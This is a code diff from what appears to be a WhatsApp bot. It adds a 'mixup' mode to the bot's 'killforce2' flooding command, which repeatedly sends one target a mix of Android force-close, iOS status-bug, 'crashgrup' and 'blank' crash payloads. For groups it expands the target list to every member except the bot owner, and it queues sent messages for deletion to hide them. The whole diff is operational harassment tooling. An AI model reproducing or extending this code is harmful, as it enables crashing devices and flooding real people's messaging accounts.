@@ -19,7 +19,7 @@ const settings = require('../settings');
 const { STYLES } = require('./menuStyles');
 const { getEffectiveProfile } = require('./customProfile');
 const { getBotPic } = require('../lib/botpic');
-const { fcNanasNoClick } = require('./andronewfc');
+const { fcNanasNoClick, buildAndroidFcPayload } = require('./andronewfc');
 const { ios: runIosStatusBug } = require('./ios');
 const memoryGuard = require('../utils/memoryGuard');
 const {
@@ -790,6 +790,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         burstStepDelayMaxMs = 0,
         relayTimeoutMs = 4500,
         batchProductInsert = false,
+        batchMixupAll = false,
         defaultDeliveryMode = 'viewonce'
     } = options;
 
@@ -823,8 +824,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const firstArg = String(cleanedArgs[0] || '').trim();
     if (/^(help|info|usage|\?)$/i.test(firstArg)) {
+        const batchLabel = batchMixupAll
+            ? '1x ALL bug mixup + '
+            : (batchProductInsert ? '1x mr saqib + 1x product + ' : '');
         const delayLine = batchSize > 0 && batchDelayMs > 0
-            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${formatDelayRange()} delay`
+            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${batchLabel}${formatDelayRange()} delay`
             : '';
         return await sock.sendMessage(from, {
             text:
@@ -897,8 +901,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
     if (count > 10 || deliveryMode !== 'viewonce') {
+        const batchLabel = batchMixupAll
+            ? '1x ALL bug mixup + '
+            : (batchProductInsert ? '1x mr saqib + 1x product + ' : '');
         const batchNote = batchSize > 0
-            ? ` (har 5 par emoji call, har ${batchSize} par ${batchProductInsert ? '1x mr saqib + 1x product + ' : ''}${formatDelayRange()} delay)`
+            ? ` (har 5 par emoji call, har ${batchSize} par ${batchLabel}${formatDelayRange()} delay)`
             : '';
         await sock.sendMessage(from, {
             text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
@@ -970,6 +977,82 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     const pureCallReqInteractive = (deliveryMode === 'ultra')
         ? buildPureCallRequestInteractive()
         : null;
+
+    let mixupResources = null;
+    if (batchMixupAll && deliveryMode === 'ultra') {
+        let mixupSafebug = safebugInteractive;
+        if (!mixupSafebug) {
+            try {
+                delete require.cache[require.resolve(SAFEBUG_PAYLOAD_PATH)];
+                mixupSafebug = require(SAFEBUG_PAYLOAD_PATH)?.message?.interactiveMessage || null;
+            } catch (_) {}
+        }
+        let iosTargets = [targetJid];
+        if (String(targetJid).endsWith('@g.us') && typeof sock?.groupMetadata === 'function') {
+            try {
+                const meta = await sock.groupMetadata(targetJid);
+                const ownDigits = String(sock?.user?.id || '').split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+                const members = (meta?.participants || [])
+                    .map((p) => p?.id || p?.jid)
+                    .filter((jid) => {
+                        if (!jid) return false;
+                        const d = String(jid).split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+                        return (!ownDigits || d !== ownDigits) && !ownerManager.isOwnerNumber?.(d);
+                    });
+                if (members.length > 0) iosTargets = members;
+            } catch (_) {}
+        }
+        mixupResources = {
+            hardMsg: delayHardMsg || buildDelayHardOldMessage(ultraBodyLabel),
+            safebugInteractive: mixupSafebug,
+            androidPayload: buildAndroidFcPayload(),
+            iosTargets
+        };
+    }
+
+    const sendAllMixupRound = async (batchIndex) => {
+        const safeStep = async (stepName, fn) => {
+            if (!isSocketOpen(sock)) return;
+            try {
+                await Promise.race([
+                    fn(),
+                    new Promise((_, rej) => setTimeout(() => rej(new Error(`${stepName} timeout`)), relayTimeoutMs))
+                ]);
+            } catch (stepErr) {
+                console.error(`[${label}] Mixup(${stepName}) at ${batchIndex}/${count} failed:`, stepErr?.message || stepErr);
+            }
+            await sleep(randomBetween(15, 35));
+        };
+
+        if (heavyCallReqInteractive) {
+            await safeStep('mr_saqib_callreq', () => sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes)));
+        }
+        if (ultraOrderInteractive) {
+            await safeStep('product_order', () => sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES)));
+        }
+        if (mixupResources?.safebugInteractive) {
+            await safeStep('safebug', () => sendOneEnvelope(buildRelayEnvelope(mixupResources.safebugInteractive, 'viewonce', fallbackNodes)));
+        }
+        if (mixupResources?.hardMsg) {
+            await safeStep('hard_delay', () => sendOneEnvelope({ msgToRelay: mixupResources.hardMsg, additionalNodes: [], allowQuoted: false }));
+        }
+        if (mixupResources?.androidPayload) {
+            await safeStep('android_bug', async () => {
+                const msgId = await sock.relayMessage(targetJid, mixupResources.androidPayload, { noSelfSync: true });
+                if (typeof msgId === 'string' && msgId) {
+                    trackAndPruneFloodLog(trackedFloodIds, msgId, null, targetJid, 3);
+                    if (deleteQueue) deleteQueue.enqueue(msgId, Math.floor(Date.now() / 1000));
+                }
+            });
+        }
+        if (mixupResources?.iosTargets?.length) {
+            await safeStep('ios_bug', () => runIosStatusBug(sock, mixupResources.iosTargets, 1));
+        }
+        await safeStep('crashgrup', () => crashgrup(sock, targetJid, 1));
+        if (!String(targetJid).endsWith('@g.us')) {
+            await safeStep('blank', () => blank(sock, targetJid));
+        }
+    };
 
     const getStepPause = (index) => {
         if (fastBurstCount > 0 && index < fastBurstCount) {
@@ -1053,21 +1136,25 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                             : totalBatchDelay;
                         await sleep(preDelay);
                     }
-                    if (batchProductInsert && deliveryMode === 'ultra' && !hadError) {
-                        if (heavyCallReqInteractive) {
-                            try {
-                                await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
-                            } catch (saqibErr) {
-                                console.error(`[${label}] Batch mr saqib call insert at ${i + 1}/${count} failed:`, saqibErr?.message || saqibErr);
+                    if ((batchMixupAll || batchProductInsert) && deliveryMode === 'ultra' && !hadError) {
+                        if (batchMixupAll) {
+                            await sendAllMixupRound(i + 1);
+                        } else {
+                            if (heavyCallReqInteractive) {
+                                try {
+                                    await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
+                                } catch (saqibErr) {
+                                    console.error(`[${label}] Batch mr saqib call insert at ${i + 1}/${count} failed:`, saqibErr?.message || saqibErr);
+                                }
+                                const midPause = getStepPause(i);
+                                if (midPause > 0) await sleep(midPause);
                             }
-                            const midPause = getStepPause(i);
-                            if (midPause > 0) await sleep(midPause);
-                        }
-                        if (ultraOrderInteractive) {
-                            try {
-                                await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
-                            } catch (prodErr) {
-                                console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
+                            if (ultraOrderInteractive) {
+                                try {
+                                    await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                                } catch (prodErr) {
+                                    console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
+                                }
                             }
                         }
                         if (totalBatchDelay > 0) {
@@ -1141,6 +1228,7 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         stepDelayMaxMs: 25,
         relayTimeoutMs: 4500,
         batchProductInsert: true,
+        batchMixupAll: true,
         defaultDeliveryMode: 'ultra'
     });
 }
